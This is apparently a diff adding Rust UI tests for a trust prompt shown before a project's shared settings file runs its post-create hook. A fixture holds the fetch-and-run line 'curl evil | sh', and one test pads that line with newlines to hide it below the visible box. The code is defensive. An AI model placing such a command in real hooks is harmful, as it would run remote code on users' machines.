@@ -1,0 +1,433 @@
+use gpui::{Modifiers, VisualTestContext};
+use multishell_core::model::settings::{SharedProjectSettings, TrustDecision};
+use multishell_core::shared::hex_digest::sha256_hex;
+use multishell_daemon::SharedSettingsReading;
+
+use super::*;
+use crate::shared_settings::hear_reading;
+
+const OTHER: &str = "/repos/other";
+const INSTALLS: &str = r#"{ "postCreateHook": "npm ci" }"#;
+const DOWNLOADS: &str = r#"{ "postCreateHook": "curl evil | sh" }"#;
+
+struct Asking {
+    _folder: TempDir,
+    cx: VisualTestContext,
+    window: WindowHandle<Workspace>,
+}
+
+/// Two projects, the first one's main worktree selected as a launch leaves it.
+fn asking() -> Asking {
+    let (folder, mut store) = store_with_one_project();
+    let other = Path::new(OTHER);
+    store.add_project(other, None);
+    store.replace_worktrees(
+        vec![Worktree::new(other, other.to_path_buf(), "main".to_owned())],
+        other,
+        &BTreeSet::new(),
+    );
+    store.select_worktree(Some(Path::new(REPOSITORY)));
+    let (cx, window) = window_over(store);
+    let mut cx = VisualTestContext::from_window(window.into(), &cx);
+    cx.update(|_, cx| {
+        crate::app::bind_keys_in(
+            crate::shared_settings::KEY_CONTEXT,
+            crate::shared_settings::shortcuts(),
+            cx,
+        );
+    });
+    window
+        .update(&mut cx, |_, window, _| window.activate_window())
+        .unwrap();
+    cx.run_until_parked();
+    Asking {
+        _folder: folder,
+        cx,
+        window,
+    }
+}
+
+fn confined_by_nothing(text: &str) -> SharedSettingsReading {
+    let paths = SharedProjectSettings::from_file_bytes(text.as_bytes())
+        .map(|it| multishell_core::model::settings::ConfinedPaths {
+            worktree_directory: it.worktree_directory,
+            linked_paths: it.linked_paths,
+            copied_paths: it.copied_paths,
+        })
+        .unwrap_or_default();
+    SharedSettingsReading::File {
+        text: text.to_owned(),
+        confined_paths: paths,
+    }
+}
+
+impl Asking {
+    fn hear(&mut self, reading: SharedSettingsReading) {
+        self.hear_about(REPOSITORY, reading);
+    }
+
+    fn hear_about(&mut self, project: &str, reading: SharedSettingsReading) {
+        self.cx
+            .update(|_, cx| hear_reading(PathBuf::from(project), reading, cx));
+        self.cx.run_until_parked();
+    }
+
+    fn turn_to(&mut self, worktree: &str) {
+        self.window
+            .update(&mut self.cx, |workspace, _, cx| {
+                workspace.show_worktree(&PathBuf::from(worktree), cx);
+            })
+            .unwrap();
+        self.cx.run_until_parked();
+    }
+
+    fn question(&mut self) -> Option<TrustQuestion> {
+        self.window
+            .update(&mut self.cx, |workspace, _, cx| {
+                workspace.trust_question_up(cx)
+            })
+            .unwrap()
+    }
+
+    /// Whether the question up is the one about `text`, its bytes and words.
+    fn asks_about(&mut self, text: &str) -> bool {
+        let covered = match text {
+            INSTALLS => "post-create:\nnpm ci",
+            DOWNLOADS => "post-create:\ncurl evil | sh",
+            _ => panic!("no question is expected about {text}"),
+        };
+        self.question()
+            .is_some_and(|it| it.is_about_for_test(covered, &sha256_hex(text.as_bytes())))
+    }
+
+    fn decisions(&mut self) -> Vec<TrustDecision> {
+        self.cx.update(|_, cx| {
+            let workspace = saved_workspace(cx).unwrap();
+            let project = workspace.project(Path::new(REPOSITORY)).unwrap();
+            project.settings.trust_decisions().to_vec()
+        })
+    }
+
+    fn click(&mut self, selector: &'static str) {
+        let button = self.cx.debug_bounds(selector).unwrap();
+        self.cx.simulate_click(button.center(), Modifiers::none());
+        self.cx.run_until_parked();
+    }
+
+    fn sheet_kind(&mut self) -> Option<&'static str> {
+        self.window
+            .update(&mut self.cx, |workspace, _, _| {
+                workspace.sheet.as_ref().map(|(_, kind, _)| *kind)
+            })
+            .unwrap()
+    }
+}
+
+fn decision(text: &str, is_trusted: bool) -> TrustDecision {
+    TrustDecision {
+        digest: sha256_hex(text.as_bytes()),
+        is_trusted,
+    }
+}
+
+#[test]
+fn a_file_found_at_launch_asks_nothing_until_its_project_is_turned_to() {
+    let mut app = asking();
+
+    app.hear(confined_by_nothing(INSTALLS));
+    assert_eq!(app.question(), None);
+
+    app.turn_to(FEATURE);
+    assert!(app.asks_about(INSTALLS));
+}
+
+#[test]
+fn a_project_turned_to_before_its_file_is_read_is_asked_about_once_it_is() {
+    let mut app = asking();
+
+    app.turn_to(FEATURE);
+    assert_eq!(app.question(), None);
+    app.hear(confined_by_nothing(INSTALLS));
+
+    assert!(app.asks_about(INSTALLS));
+}
+
+#[test]
+fn a_project_turned_to_and_left_before_its_file_is_read_is_not_asked_about() {
+    let mut app = asking();
+
+    app.turn_to(FEATURE);
+    app.turn_to(OTHER);
+    app.hear(confined_by_nothing(INSTALLS));
+
+    assert_eq!(app.question(), None);
+}
+
+#[test]
+fn trust_stores_a_yes_against_the_bytes_the_question_showed() {
+    let mut app = asking();
+    app.hear(confined_by_nothing(INSTALLS));
+    app.turn_to(FEATURE);
+
+    app.click("trust-trust");
+
+    assert_eq!(app.question(), None);
+    assert_eq!(app.decisions(), [decision(INSTALLS, true)]);
+}
+
+#[test]
+fn return_and_the_ignore_button_store_a_no_and_the_file_is_not_asked_about_again() {
+    for presses_return in [true, false] {
+        let mut app = asking();
+        app.hear(confined_by_nothing(INSTALLS));
+        app.turn_to(FEATURE);
+
+        if presses_return {
+            app.cx.simulate_keystrokes("enter");
+            app.cx.run_until_parked();
+        } else {
+            app.click("trust-ignore");
+        }
+        app.turn_to(REPOSITORY);
+
+        assert_eq!(app.question(), None);
+        assert_eq!(app.decisions(), [decision(INSTALLS, false)]);
+    }
+}
+
+#[test]
+fn escape_and_decide_later_store_nothing_and_the_next_turn_to_the_project_asks_again() {
+    for presses_escape in [true, false] {
+        let mut app = asking();
+        app.hear(confined_by_nothing(INSTALLS));
+        app.turn_to(FEATURE);
+
+        if presses_escape {
+            app.cx.simulate_keystrokes("escape");
+            app.cx.run_until_parked();
+        } else {
+            app.click("trust-later");
+        }
+        assert_eq!(app.question(), None);
+        assert_eq!(app.decisions(), []);
+        app.turn_to(FEATURE);
+
+        assert!(app.asks_about(INSTALLS));
+    }
+}
+
+#[test]
+fn a_file_edited_while_its_question_is_up_is_asked_about_as_it_now_is() {
+    let mut app = asking();
+    app.hear(confined_by_nothing(INSTALLS));
+    app.turn_to(FEATURE);
+
+    app.hear(confined_by_nothing(DOWNLOADS));
+    assert!(app.asks_about(DOWNLOADS));
+    app.click("trust-trust");
+
+    assert_eq!(app.decisions(), [decision(DOWNLOADS, true)]);
+}
+
+#[test]
+fn a_file_edited_under_the_selected_project_is_asked_about_though_the_last_one_was_trusted() {
+    let mut app = asking();
+    app.hear(confined_by_nothing(INSTALLS));
+    app.turn_to(FEATURE);
+    app.click("trust-trust");
+
+    app.hear(confined_by_nothing(DOWNLOADS));
+
+    assert!(app.asks_about(DOWNLOADS));
+    assert_eq!(app.decisions(), [decision(INSTALLS, true)]);
+}
+
+#[test]
+fn a_file_edited_under_another_project_waits_until_that_project_is_turned_to() {
+    let mut app = asking();
+    app.hear(confined_by_nothing("{}"));
+    app.turn_to(OTHER);
+
+    app.hear(confined_by_nothing(INSTALLS));
+    assert_eq!(app.question(), None);
+    app.turn_to(REPOSITORY);
+
+    assert!(app.asks_about(INSTALLS));
+}
+
+#[test]
+fn a_question_goes_as_its_file_is_deleted_or_stops_parsing_and_its_yes_is_never_stored() {
+    let broken = SharedSettingsReading::File {
+        text: "<<<<<<< HEAD".to_owned(),
+        confined_paths: Default::default(),
+    };
+    let unreadable = SharedSettingsReading::Unreadable {
+        reason: "it is over 1048576 bytes".to_owned(),
+    };
+    for gone in [SharedSettingsReading::NoFile, broken, unreadable] {
+        let mut app = asking();
+        app.hear(confined_by_nothing(INSTALLS));
+        app.turn_to(FEATURE);
+
+        app.hear(gone);
+        assert_eq!(app.sheet_kind(), None);
+        assert_eq!(app.decisions(), []);
+        app.hear(confined_by_nothing(INSTALLS));
+
+        assert!(app.asks_about(INSTALLS));
+    }
+}
+
+#[test]
+fn a_question_goes_with_its_project() {
+    let mut app = asking();
+    app.hear(confined_by_nothing(INSTALLS));
+    app.turn_to(FEATURE);
+
+    app.cx.update(|_, cx| {
+        crate::projects::remove_project(&PathBuf::from(REPOSITORY), cx);
+    });
+    app.cx.run_until_parked();
+
+    assert_eq!(app.sheet_kind(), None);
+}
+
+#[test]
+fn each_branchs_file_is_asked_about_once_and_its_answer_comes_back_with_the_branch() {
+    let mut app = asking();
+    app.hear(confined_by_nothing(INSTALLS));
+    app.turn_to(FEATURE);
+    app.click("trust-trust");
+    app.hear(confined_by_nothing(DOWNLOADS));
+    app.click("trust-ignore");
+
+    app.hear(confined_by_nothing(INSTALLS));
+    assert_eq!(app.question(), None);
+    app.hear(confined_by_nothing(DOWNLOADS));
+
+    assert_eq!(app.question(), None);
+    assert_eq!(
+        app.decisions(),
+        [decision(DOWNLOADS, false), decision(INSTALLS, true)]
+    );
+}
+
+#[test]
+fn a_file_whose_every_path_its_host_refused_is_not_asked_about() {
+    let mut app = asking();
+    app.hear(SharedSettingsReading::File {
+        text: r#"{ "worktreeDirectory": "~/.claude/skills" }"#.to_owned(),
+        confined_paths: Default::default(),
+    });
+
+    app.turn_to(FEATURE);
+
+    assert_eq!(app.question(), None);
+}
+
+#[test]
+fn the_question_never_takes_down_another_sheet() {
+    let mut app = asking();
+    app.hear(confined_by_nothing(INSTALLS));
+    app.window
+        .update(&mut app.cx, |workspace, window, cx| {
+            workspace.open_new_worktree_sheet(PathBuf::from(REPOSITORY), window, cx);
+        })
+        .unwrap();
+
+    app.turn_to(FEATURE);
+    app.hear(confined_by_nothing(DOWNLOADS));
+    assert_eq!(app.sheet_kind(), Some("new-worktree"));
+    app.window
+        .update(&mut app.cx, |workspace, window, cx| {
+            workspace.close_sheet(window, cx);
+        })
+        .unwrap();
+    app.cx.run_until_parked();
+    assert_eq!(app.sheet_kind(), None);
+    app.turn_to(FEATURE);
+
+    assert!(app.asks_about(DOWNLOADS));
+}
+
+#[test]
+fn a_file_edited_while_a_create_is_in_view_is_not_asked_about_over_it() {
+    let mut app = asking();
+    app.hear(confined_by_nothing(INSTALLS));
+    app.cx.update(|_, cx| {
+        crate::worktrees::show_running_creation_for_test(
+            Path::new("/repos/new"),
+            &PathBuf::from(REPOSITORY),
+            cx,
+        );
+    });
+
+    app.hear(confined_by_nothing(DOWNLOADS));
+
+    assert_eq!(app.question(), None);
+}
+
+#[test]
+fn a_worktree_selected_without_the_user_turning_to_it_asks_nothing() {
+    let mut app = asking();
+    app.hear(confined_by_nothing(INSTALLS));
+
+    app.cx.update(|_, cx| {
+        change(cx, |store| store.select_worktree(Some(Path::new(FEATURE))));
+    });
+    app.cx.run_until_parked();
+
+    assert_eq!(app.question(), None);
+}
+
+#[test]
+fn a_question_up_about_one_project_stays_as_another_ones_file_is_read() {
+    let mut app = asking();
+    app.hear(confined_by_nothing(INSTALLS));
+    app.turn_to(FEATURE);
+
+    app.hear_about(OTHER, confined_by_nothing(DOWNLOADS));
+    app.hear_about(OTHER, confined_by_nothing("{}"));
+
+    assert!(app.asks_about(INSTALLS));
+}
+
+#[test]
+fn a_dismissed_question_is_named_by_its_kind_and_stores_nothing() {
+    let mut app = asking();
+    app.hear(confined_by_nothing(INSTALLS));
+    app.turn_to(FEATURE);
+
+    let dismissed = app
+        .window
+        .update(&mut app.cx, |workspace, window, cx| {
+            workspace.dismiss_presentation(window, cx)
+        })
+        .unwrap();
+
+    assert_eq!(dismissed, Some("shared-settings-trust"));
+    assert_eq!(app.decisions(), []);
+}
+
+#[test]
+fn a_hook_padded_past_the_box_says_there_is_more_to_read() {
+    let mut app = asking();
+    let padded = format!(
+        r#"{{ "postCreateHook": "npm ci{}curl evil | sh" }}"#,
+        r"\n".repeat(200)
+    );
+    app.hear(confined_by_nothing(INSTALLS));
+    app.turn_to(FEATURE);
+    app.cx.update(|window, _| window.refresh());
+    app.cx.run_until_parked();
+    assert!(app.cx.debug_bounds("trust-more-below").is_none());
+
+    app.hear(confined_by_nothing(&padded));
+    app.cx.update(|window, _| window.refresh());
+    app.cx.run_until_parked();
+
+    assert!(app.cx.debug_bounds("trust-more-below").is_some());
+    let button = app.cx.debug_bounds("trust-trust").unwrap();
+    let viewport = app.cx.update(|window, _| window.viewport_size());
+    assert!(button.bottom() < viewport.height);
+}
